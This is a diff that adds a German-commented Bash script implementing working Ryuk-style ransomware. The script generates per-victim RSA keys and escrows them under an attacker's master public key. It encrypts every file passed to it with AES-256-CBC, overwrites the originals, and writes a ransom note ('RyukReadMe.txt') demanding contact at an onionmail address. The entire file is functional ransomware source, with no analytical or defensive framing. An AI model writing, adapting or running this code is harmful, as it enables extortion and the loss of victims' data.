@@ -1,0 +1,117 @@
+#!/usr/bin/env bash
+set -euo pipefail
+
+IV_ZERO="00000000000000000000000000000000"
+GLOBAL_PUB="rsa_global_key_public.pem"
+SCRIPT_NAME="$(basename "$0")"
+
+# Prüfen, ob Dateinamen als Argumente übergeben wurden
+if [[ $# -eq 0 ]]; then
+    echo "Verwendung: $0 <datei1> [datei2 ...]"
+    exit 1
+fi
+
+# Prüfen, ob der globale Public Key des Angreifers vorhanden ist
+if [[ ! -f "$GLOBAL_PUB" ]]; then
+    echo "Fehler: $GLOBAL_PUB nicht gefunden!"
+    exit 1
+fi
+
+# ==============================================================================
+# PHASE 1: Opferspezifische Schlüssel erzeugen & absichern
+# ==============================================================================
+
+# 1. Zufälligen AES-256 Sitzungsschlüssel (aes_victim_key) generieren
+aes_victim_key=$(openssl rand -hex 32)
+
+# 2. Lokales RSA-2048 Schlüsselpaar für das Opfer erzeugen
+openssl genrsa -out rsa_victim_key_private.pem 2048 2>/dev/null
+openssl rsa -in rsa_victim_key_private.pem -pubout -out rsa_victim_key_public.pem 2>/dev/null
+
+# 3. Privaten Opfer-RSA-Key mit aes_victim_key per AES-256-CBC (IV=0) verschlüsseln
+openssl enc -aes-256-cbc -in rsa_victim_key_private.pem -out victim_private.enc \
+    -K "$aes_victim_key" -iv "$IV_ZERO"
+rm -f rsa_victim_key_private.pem
+
+# 4. aes_victim_key mit dem globalen RSA-Masterkey verschlüsseln
+printf "%s" "$aes_victim_key" | openssl pkeyutl -encrypt -pubin \
+    -inkey "$GLOBAL_PUB" -out victim_key.enc
+
+# Klartext-Sitzungsschlüssel aus dem Speicher löschen
+unset aes_victim_key
+
+# ==============================================================================
+# PHASE 2: Alle übergebenen Dateien einzeln verschlüsseln
+# ==============================================================================
+
+for file in "$@"; do
+    # Verzeichnisse, das Skript selbst und Schlüssel-/Notizdateien überspringen
+    if [[ ! -f "$file" ]] || \
+       [[ "$(basename "$file")" == "$SCRIPT_NAME" ]] || \
+       [[ "$file" == *.pem ]] || \
+       [[ "$file" == *.enc ]] || \
+       [[ "$file" == "RyukReadMe.txt" ]]; then
+        continue
+    fi
+
+    # 1. Individuellen AES-256 Dateischlüssel generieren
+    aes_file_key=$(openssl rand -hex 32)
+
+    tmp_cipher=$(mktemp)
+    tmp_key=$(mktemp)
+
+    # 2. Originaldatei per AES-256-CBC (IV=0) verschlüsseln
+    openssl enc -aes-256-cbc -in "$file" -out "$tmp_cipher" \
+        -K "$aes_file_key" -iv "$IV_ZERO"
+
+    # 3. aes_file_key mit rsa_victim_key_public verschlüsseln (ergibt 256 Byte)
+    printf "%s" "$aes_file_key" | openssl pkeyutl -encrypt -pubin \
+        -inkey rsa_victim_key_public.pem -out "$tmp_key"
+
+    # 4. 256-Byte-Key ans Dateiende hängen & Originaldatei ersetzen
+    cat "$tmp_key" >> "$tmp_cipher"
+    mv "$tmp_cipher" "$file"
+
+    rm -f "$tmp_key"
+    unset aes_file_key
+done
+
+# Öffentlichen Opfer-Key nach Abschluss entfernen (nur .enc-Dateien bleiben)
+rm -f rsa_victim_key_public.pem
+
+# ==============================================================================
+# PHASE 3: Ransom Note ausgeben & im Verzeichnis ablegen
+# ==============================================================================
+
+RANSOM_NOTE=$(cat << 'EOF'
+========================================================================
+   ____  __   __ _   _  _  __
+  |  _ \ \ \ / /| | | || |/ /
+  | |_) | \ V / | | | || ' / 
+  |  _ <   | |  | |_| || . \ 
+  |_| \_\  |_|   \___/ |_|\_\
+
+  ALLE DEINE DATEN WURDEN MIT MILITÄRISCHER KRYPTOGRAFIE VERSCHLÜSSELT!
+========================================================================
+
+  Jede deiner Dateien wurde mit einem eigenen AES-256-Schlüssel und
+  RSA-2048 gesichert. Ohne unseren privaten Master-Key ist eine
+  Wiederherstellung mathematisch unmöglich.
+
+  [!] WARNUNG:
+      - Verändere oder lösche keine verschlüsselten Dateien.
+      - Lösche NICHT die Dateien 'victim_key.enc' und 'victim_private.enc'.
+      - Ein Neustart oder eigene Entschlüsselungsversuche führen zum
+        unwiderruflichen Verlust aller Daten.
+
+  Für den Erhalt des Decryptors kontaktiere uns und sende deine
+  persönliche ID-Datei ('victim_key.enc') an:
+  >> ryuk_decrypt_support@onionmail.org
+
+  Deine Zeit läuft.
+========================================================================
+EOF
+)
+
+echo "$RANSOM_NOTE"
+echo "$RANSOM_NOTE" > RyukReadMe.txt
